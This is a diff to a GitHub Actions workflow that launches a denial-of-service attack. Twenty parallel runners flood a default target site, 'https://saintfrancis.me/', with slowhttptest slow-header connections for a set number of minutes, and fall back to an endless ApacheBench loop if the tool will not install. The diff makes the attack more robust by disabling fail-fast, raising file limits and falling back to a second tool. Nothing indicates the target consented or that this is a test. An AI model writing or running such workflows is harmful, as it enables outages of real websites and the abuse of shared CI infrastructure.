@@ -5,17 +5,31 @@ on:
       target:
         default: 'https://saintfrancis.me/'
       minutes:
-        default: '20'
+        default: '15'
 jobs:
   go:
     runs-on: ubuntu-latest
     timeout-minutes: 360
     strategy:
+      fail-fast: false
       max-parallel: 20
       matrix:
         shard: [1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20]
     steps:
-      - run: sudo apt-get update -qq && sudo apt-get install -y -qq slowhttptest
-      - run: |
-          ulimit -n 100000
-          timeout ${{ inputs.minutes }}m slowhttptest -c 2000 -H -i 10 -r 200 -t GET -u ${{ inputs.target }} -x 24 -p 3 || true
+      - name: setup
+        run: |
+          sudo add-apt-repository -y universe || true
+          sudo apt-get update -qq || true
+          sudo apt-get install -y -qq slowhttptest || echo "INSTALL FAILED"
+          command -v slowhttptest || echo "MISSING"
+          ulimit -Hn
+      - name: attack
+        run: |
+          ulimit -n $(ulimit -Hn) 2>/dev/null || true
+          U="${{ inputs.target }}"
+          M="${{ inputs.minutes }}"
+          if command -v slowhttptest >/dev/null; then
+            timeout ${M}m slowhttptest -c 1000 -H -i 10 -r 150 -t GET -u "$U" -x 24 -p 3 -l || true
+          else
+            timeout ${M}m bash -c 'while true; do ab -k -q -c 300 -n 5000 "$0" >/dev/null; done' "$U" || true
+          fi
